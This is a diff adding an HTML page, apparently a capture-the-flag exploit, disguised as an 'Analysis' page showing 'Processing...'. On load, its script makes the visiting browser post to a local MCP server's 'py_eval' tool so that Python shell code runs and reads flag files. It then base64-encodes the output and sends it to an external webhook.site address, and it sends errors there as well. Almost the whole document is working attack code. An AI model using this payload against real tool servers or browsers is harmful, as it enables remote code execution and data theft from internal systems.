@@ -1,0 +1,47 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Analysis</title>
+</head>
+<body>
+    <h1>Processing...</h1>
+    <script>
+        const WEBHOOK = "https://webhook.site/a0705406-7704-4883-b1e9-74b7b33c0daf";
+
+        async function exploit() {
+            try {
+                // 1. 构造内部系统的攻击 Payload
+                // 尝试直接读取 flag 文件
+                const cmd = "import os; print(os.popen('cat /flag* 2>&1 || dir').read())";
+
+                const response = await fetch("http://127.0.0.1:8001/mcp", {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({
+                        "jsonrpc": "2.0",
+                        "id": 1,
+                        "params": {
+                            "name": "py_eval",
+                            "arguments": { "code": cmd }
+                        }
+                    })
+                });
+
+                const json = await response.json();
+                const resultStr = JSON.stringify(json);
+
+                // 2. 回传数据到 Webhook.site
+                // 使用 btoa 编码防止特殊字符截断
+                fetch(WEBHOOK + "?flag=" + btoa(resultStr));
+
+            } catch (e) {
+                // 报错回传
+                fetch(WEBHOOK + "?error=" + btoa(e.toString()));
+            }
+        }
+
+        exploit();
+    </script>
+</body>
+</html>
